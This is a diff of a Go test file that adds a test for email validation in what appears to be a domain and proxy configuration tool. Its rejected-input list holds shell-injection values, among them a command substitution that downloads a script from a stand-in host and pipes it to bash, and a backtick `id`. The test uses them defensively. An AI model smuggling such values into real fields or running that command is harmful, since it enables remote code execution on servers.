@@ -188,3 +188,28 @@ func TestSetProxy_FailedSwitchKeepsTheOldProxy(t *testing.T) {
 		t.Fatal("unknown proxy should be refused")
 	}
 }
+
+func TestValidateDomain_EmailIsAPlainAddress(t *testing.T) {
+	ok := []string{"", "ops@example.com", "first.last+berth@mail.example.co.uk", "a_b-c%d@x-y.io"}
+	bad := []string{
+		"x@$(curl${IFS}evil.sh|bash)",
+		"x@`id`",
+		`x"@example.com`,
+		"o'brien@example.com",
+		"x@example",
+		"no-at-sign.example.com",
+		"x@example.com\n",
+		"x @example.com",
+		"x@exa;mple.com",
+	}
+	for _, e := range ok {
+		if err := validateDomain(DomainInput{Host: "app.example.com", Upstream: "3000", Email: e}); err != nil {
+			t.Errorf("%q refused: %v", e, err)
+		}
+	}
+	for _, e := range bad {
+		if err := validateDomain(DomainInput{Host: "app.example.com", Upstream: "3000", Email: e}); err == nil {
+			t.Errorf("%q accepted", e)
+		}
+	}
+}
